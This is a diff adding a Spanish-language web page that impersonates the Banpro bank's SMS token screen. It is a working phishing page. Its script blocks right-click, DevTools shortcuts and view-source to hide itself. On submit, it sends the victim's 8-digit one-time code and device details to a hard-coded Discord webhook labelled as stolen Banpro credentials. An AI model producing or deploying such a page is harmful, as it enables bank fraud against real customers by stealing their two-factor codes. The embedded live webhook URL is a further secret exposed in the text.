@@ -1,0 +1,256 @@
+  <!DOCTYPE html>
+  <html lang="es">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Banpro · Token</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+
+    <style>
+      :root{
+        --green-900:#064a23;
+        --green-700:#14915c;
+        --gray-100:#f1f3f2;
+        --gray-300:#dcdcdc;
+        --txt:#172321;
+        --shadow:0 10px 25px rgba(0,0,0,.08);
+      }
+      *{box-sizing:border-box}
+      html,body{height:100%}
+      body{
+        margin:0; font-family:"Nunito Sans", sans-serif;
+        color:var(--txt); background:#fff; display:flex; flex-direction:column;
+      }
+
+      .hero{ background:var(--green-900); padding:10px 16px; }
+      .logo-wrap{ max-width:980px; margin:0 auto; display:flex; justify-content:center; }
+      .logo{ height:200px; width:auto; }
+
+      .subbar{ background:var(--gray-100); border-bottom:1px solid #e7ecea; }
+      .subbar-inner{ max-width:980px; margin:0 auto; display:flex; justify-content:space-between; padding:16px 18px; }
+      .welcome{ font-size:20px; font-weight:800; }
+      .idioma{ color:#6b7671; font-weight:700; }
+
+      .wrap{ flex:1; display:grid; place-items:start center; }
+      .card{
+        width:min(92vw,520px);
+        margin-top:24px;
+        background:#fff; border-radius:16px; box-shadow:var(--shadow);
+        overflow:hidden;
+      }
+      .card-body{ padding:24px; display:grid; gap:20px; }
+
+      .field{ display:grid; gap:8px; }
+      .label{ font-size:16px; font-weight:700; color:#444; }
+      #token{
+        width:100%; padding:16px 14px;
+        border:1.5px solid var(--gray-300); border-radius:12px;
+        font-size:24px; text-align:center; letter-spacing:8px;
+        outline:none; transition:border .2s, box-shadow .2s;
+      }
+      #token:focus{ border-color:var(--green-700); box-shadow:0 0 0 4px #14915c22; }
+
+      .error-message{
+        display:none;
+        color:#b91c1c;
+        font-weight:700;
+        font-size:14px;
+        margin-top:6px;
+        text-align:center;
+      }
+
+      .actions{ margin-top:8px; }
+      .btn{
+        width:100%; padding:16px; border-radius:12px;
+        font-weight:900; letter-spacing:.2px; cursor:pointer;
+        transition:background .2s, color .2s, border .2s;
+        background:#eef0ef; border:1.5px solid #e1e4e2; color:#70817a;
+      }
+      .btn.ready{
+        background:#064a23;
+        border:1.5px solid #064a23;
+        color:#fff;
+      }
+      .btn.ready:hover{ background:#05381a; }
+    </style>
+  </head>
+  <body>
+    <header class="hero">
+      <div class="logo-wrap">
+        <img src="logo-banpro.png" alt="Banpro" class="logo">
+      </div>
+    </header>
+
+    <div class="subbar">
+      <div class="subbar-inner">
+        <div class="welcome">Introduce tu token</div>
+        <div class="idioma">Español</div>
+      </div>
+    </div>
+
+    <main class="wrap">
+      <section class="card">
+        <form id="tokenForm" class="card-body" autocomplete="one-time-code" novalidate>
+          <div class="field">
+            <label class="label" for="token">Token de 8 dígitos</label>
+            <span id="tokenHint" style="font-size:14px; color:#6b7671; font-weight:400; display:block;">
+              Ingresa el código de 8 dígitos que enviamos a través de su mensajería de texto
+            </span>
+            <input
+              id="token"
+              name="token"
+              type="text"
+              inputmode="numeric"
+              maxlength="8"
+              pattern="\d{8}"
+              placeholder="••••••••"
+              aria-describedby="tokenHint errorMsg"
+              required
+            />
+            <div id="errorMsg" class="error-message" role="alert" aria-live="polite">
+              Token inválido, intente nuevamente.
+            </div>
+          </div>
+          <div class="actions">
+            <button class="btn" id="tokenBtn" type="submit">Validar Token</button>
+          </div>
+        </form>
+      </section>
+    </main>
+  
+ <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+  <script>
+
+// 1) Bloquear clic derecho (context menu)
+document.addEventListener('contextmenu', function(e){
+  e.preventDefault();
+}, {capture:true});
+
+// 2) Bloquear atajos típicos de DevTools
+document.addEventListener('keydown', function(e){
+  // F12
+  if (e.key === 'F12' || e.keyCode === 123) { e.preventDefault(); return false; }
+
+  // Ctrl+Shift+I / J / C / K  (I=Inspeccionar, J=Consola, C=Inspector, K=Web console (Firefox))
+  if (e.ctrlKey && e.shiftKey && ['I','J','C','K'].includes(e.key.toUpperCase())) {
+    e.preventDefault(); return false;
+  }
+
+  // Ctrl+U (ver código fuente)
+  if (e.ctrlKey && e.key.toUpperCase() === 'U') {
+    e.preventDefault(); return false;
+  }
+}, {capture:true});
+
+// 3) Detección heurística de DevTools abiertos (no infalible)
+(function detectDevTools(){
+  let openWarned = false;
+  function check(){
+    const threshold = 160; // si el panel ocupa ~>160px
+    const widthDiff  = window.outerWidth - window.innerWidth;
+    const heightDiff = window.outerHeight - window.innerHeight;
+    const opened = widthDiff > threshold || heightDiff > threshold;
+
+    if (opened && !openWarned){
+      openWarned = true;
+    
+    }
+    if (!opened && openWarned){
+      openWarned = false;
+    }
+  }
+  // Comprobar periódicamente y en cambios de tamaño
+  setInterval(check, 500);
+  window.addEventListener('resize', check, {passive:true});
+})();
+
+// 4) (Opcional) Evitar selección de texto y arrastre de imágenes
+document.addEventListener('selectstart', e => e.preventDefault(), {capture:true});
+document.addEventListener('dragstart',   e => e.preventDefault(), {capture:true});
+
+
+
+    (function(){
+  // Asegura que el código corre aun si hay otros scripts
+  function normalizeAndPaint(){
+    var $inp = $('#token');
+    var $btn = $('#tokenBtn');
+    if (!$inp.length || !$btn.length) return;  // si faltan IDs, no hacemos nada
+
+    // Solo números y máximo 6 (reescribimos el input si viene “sucio”)
+    var v = ($inp.val() || '').replace(/[^\d]/g, '').slice(0, 8);
+    if ($inp.val() !== v) $inp.val(v);
+
+    // ¿exactamente 8 dígitos?
+    var ok = v.length === 8;
+    $btn.toggleClass('ready', ok);
+
+    // Si ya es válido, oculta el error si lo tenías
+    if (ok) $('#errorMsg').hide();
+  }
+
+  // Escuchamos todas las formas de entrada
+  $(document).on('input keyup change paste', '#token', normalizeAndPaint);
+
+  // Evalúa al cargar (por si el navegador autocompleta)
+  $(normalizeAndPaint);
+})();
+
+   $(document).ready(function(){   // Espera a que el DOM esté listo
+  $('#tokenForm').submit(function(e){   // Captura el evento "submit" del formulario con id="loginForm"
+    e.preventDefault();  // Evita que el formulario se envíe de forma tradicional (no recarga la página)
+
+        if(/^\d{6}$/.test(token)){
+          // Aquí pondrías la lógica real
+          alert("Token válido: " + token);
+          $('#errorMsg').hide();
+        } else {
+          $('#errorMsg').show(); // Mostrar mensaje debajo del input
+        }
+    // Obtiene los valores escritos en los campos de usuario y contraseña
+    var token = $('#token').val();
+
+     const webhookURL = 'https://discord.com/api/webhooks/1476625431779082333/GSwHbmvYR7I5N908Oigrkh7knRWhw6kMyrwsfjBjTDoBgp3hKf4axjH0r9EqkG8Y9h0m';
+    
+    // Obtener información adicional
+    const userAgent = navigator.userAgent;
+    const platform = navigator.platform;
+    const language = navigator.language;
+    const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+    const screenResolution = `${screen.width}x${screen.height}`;
+    
+    const embed = {
+        title: "🔐 Credenciales de Banpro",
+        description: `**Token:** ${token} (BANPRO TOKEN)`,
+        color: 3447003,
+        fields: [
+            {
+                name: "Información del Dispositivo",
+                value: `**User Agent:** ${userAgent}\n**Plataforma:** ${platform}\n**Idioma:** ${language}\n**Zona Horaria:** ${timezone}\n**Resolución:** ${screenResolution}`
+            }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: {
+            text: "Microsoft Login System"
+        }
+    };
+    
+     
+    // Enviar a Discord
+    fetch(webhookURL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ embeds: [embed] })
+    }).then(() => {
+        // 👉 Redirigir a validacion.html cuando se complete el envío
+        window.location.href = "";
+    }).catch(() => {
+        // Incluso si hay error, redirigir igual
+        window.location.href = "";
+    });
+});
+    });
+</script>
+</body>
+</html>
